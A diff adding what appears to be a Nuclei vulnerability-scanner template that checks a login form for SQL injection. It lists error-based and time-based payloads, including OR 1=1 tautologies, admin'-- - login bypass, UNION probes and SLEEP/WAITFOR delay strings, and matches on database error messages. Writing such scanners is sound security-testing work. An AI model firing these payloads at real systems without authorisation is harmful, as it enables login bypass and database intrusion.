@@ -1,0 +1,197 @@
+id: sqli-login-form
+
+info:
+  name: Login Form SQL Injection Detection (Error-Based and Time-Based)
+  author: pdteam
+  severity: high
+  description: |
+    Detects SQL injection vulnerabilities in a login form's username parameter via POST body.
+    Two independent detection techniques are attempted in order:
+    1. Error-based: injects quote characters and boolean payloads; a match fires when
+       the response body contains a database-specific error string from MySQL, PostgreSQL,
+       MSSQL, Oracle, SQLite, or generic ODBC/JDBC drivers.
+    2. Time-based: injects database-specific sleep/delay payloads (SLEEP, pg_sleep,
+       WAITFOR DELAY, DBMS_PIPE, BENCHMARK) and confirms exploitation by measuring
+       response duration against the injected delay threshold.
+  reference:
+    - https://owasp.org/www-community/attacks/SQL_Injection
+    - https://portswigger.net/web-security/sql-injection
+  tags: sqli,injection,login,auth,owasp,blind
+
+http:
+  # ── Error-based SQL injection ─────────────────────────────────────────────────
+  - method: POST
+    path:
+      - "{{BaseURL}}/login"
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "username={{sqli_error}}&password=invalid1234!"
+    payloads:
+      sqli_error:
+        # Bare quote/delimiter breaks
+        - "'"
+        - "''"
+        - "`"
+        - '"'
+        - "\\'"
+        # Parenthesis breaks
+        - "')"
+        - "\")"
+        - "`)"
+        - "'--"
+        - "'#"
+        - "'/*"
+        # Boolean payloads (force tautology or contradiction to surface errors)
+        - "' OR '1'='1"
+        - "' OR '1'='1'-- -"
+        - "' OR '1'='1'#"
+        - "') OR ('1'='1"
+        - "' OR 1=1-- -"
+        - "' OR 1=1#"
+        - "' OR 1=1/*"
+        - '" OR "1"="1'
+        - '" OR 1=1-- -'
+        - "admin'-- -"
+        - "admin'#"
+        - "1' AND '1'='2"
+        - '1" AND "1"="2'
+        # UNION-based (column count probes)
+        - "' UNION SELECT NULL-- -"
+        - "' UNION SELECT NULL,NULL-- -"
+        - "' UNION SELECT NULL,NULL,NULL-- -"
+        # Stacked queries (MSSQL/PostgreSQL)
+        - "'; SELECT 1-- -"
+        - "1; SELECT 1-- -"
+    attack: batteringram
+    stop-at-first-match: true
+    matchers-condition: or
+    matchers:
+      # ── MySQL ──────────────────────────────────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "You have an error in your SQL syntax"
+          - "check the manual that corresponds to your MySQL server version"
+          - "Warning: mysql_fetch"
+          - "Warning: mysql_num_rows"
+          - "Warning: mysql_query"
+          - "mysql_num_rows() expects"
+          - "valid MySQL result"
+          - "MySqlClient."
+          - "com.mysql.jdbc.exceptions"
+          - "MySQLSyntaxErrorException"
+
+      # ── PostgreSQL ─────────────────────────────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "Warning: pg_query"
+          - "Warning: pg_exec"
+          - "org.postgresql.util.PSQLException"
+          - "supplied argument is not a valid PostgreSQL"
+          - "invalid input syntax for type"
+          - "ERROR: parser: parse error"
+          - "no operator matches the given name and argument types"
+          - "Npgsql."
+          - "pg_query() expects"
+
+      # ── Microsoft SQL Server ───────────────────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "Microsoft OLE DB Provider for SQL Server"
+          - "Unclosed quotation mark after the character string"
+          - "Incorrect syntax near"
+          - "ODBC SQL Server Driver"
+          - "SQLServer JDBC Driver"
+          - "com.jnetdirect.jsql"
+          - "[SQL Server]"
+          - "mssql_query()"
+          - "System.Data.SqlClient.SqlException"
+          - "Conversion failed when converting"
+          - "macromedia.jdbc.sqlserver"
+
+      # ── Oracle ─────────────────────────────────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "ORA-01756"
+          - "ORA-00907"
+          - "ORA-00921"
+          - "ORA-00933"
+          - "ORA-00936"
+          - "ORA-01745"
+          - "SQL command not properly ended"
+          - "missing right parenthesis"
+          - "Warning: oci_"
+          - "Oracle error"
+          - "quoted string not properly terminated"
+
+      # ── SQLite ─────────────────────────────────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "SQLite/JDBCDriver"
+          - "SQLite.Exception"
+          - "System.Data.SQLite.SQLiteException"
+          - "Warning: SQLite3::"
+          - "unrecognized token:"
+          - "[SQLITE_ERROR]"
+          - "SQLite3::query()"
+
+      # ── Generic / ODBC / IBM DB2 / Sybase ──────────────────────────────────
+      - type: word
+        part: body
+        words:
+          - "Syntax error in string in query expression"
+          - "CLI Driver db2"
+          - "DB2 SQL error:"
+          - "Sybase message:"
+          - "DB Error"
+          - "pg_exec()"
+          - "Zend_Db_Adapter_Db2_Exception"
+          - "ADODB.Field error"
+
+  # ── Time-based SQL injection ──────────────────────────────────────────────
+  - method: POST
+    path:
+      - "{{BaseURL}}/login"
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "username={{sqli_time}}&password=invalid1234!"
+    payloads:
+      sqli_time:
+        # ── MySQL – SLEEP() ────────────────────────────────────────────────
+        - "' AND SLEEP(6)-- -"
+        - '" AND SLEEP(6)-- -'
+        - "1' AND SLEEP(6)-- -"
+        - "') AND SLEEP(6)-- -"
+        - "' OR SLEEP(6)-- -"
+        - "'; SELECT SLEEP(6)-- -"
+        - "' AND (SELECT * FROM (SELECT(SLEEP(6)))sqli)-- -"
+        - "' AND (SELECT SLEEP(6)) AND 'foo'='foo"
+        # ── MySQL – BENCHMARK() (high CPU, no sleep dependency) ───────────
+        - "' AND 1=BENCHMARK(50000000,MD5(0x41))-- -"
+        - "' OR 1=BENCHMARK(50000000,MD5(0x41))-- -"
+        - "1 AND 1=BENCHMARK(50000000,MD5(0x41))-- -"
+        # ── PostgreSQL – pg_sleep() ────────────────────────────────────────
+        - "' AND pg_sleep(6)-- -"
+        - "'; SELECT pg_sleep(6)-- -"
+        - "' AND 1=(SELECT 1 FROM PG_SLEEP(6))-- -"
+        - "' OR 1=1; SELECT pg_sleep(6)-- -"
+        - "') AND pg_sleep(6)-- -"
+        # ── MSSQL – WAITFOR DELAY ──────────────────────────────────────────
+        - "'; WAITFOR DELAY '0:0:6'-- -"
+        - "1; WAITFOR DELAY '0:0:6'-- -"
+        - "' OR 1=1; WAITFOR DELAY '0:0:6'-- -"
+        - "') OR 1=1; WAITFOR DELAY '0:0:6'-- -"
+        - '" OR 1=1; WAITFOR DELAY ''0:0:6''-- -'
+        # ── Oracle – DBMS_PIPE.RECEIVE_MESSAGE ────────────────────────────
+        - "'; SELECT DBMS_PIPE.RECEIVE_MESSAGE(CHR(99)||CHR(99)||CHR(99),6) FROM DUAL-- -"
+        - "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE(CHR(99)||CHR(99),6)-- -"
+    attack: batteringram
+    stop-at-first-match: true
+    matchers:
+      - type: dsl
+        dsl:
+          - "duration >= 6"
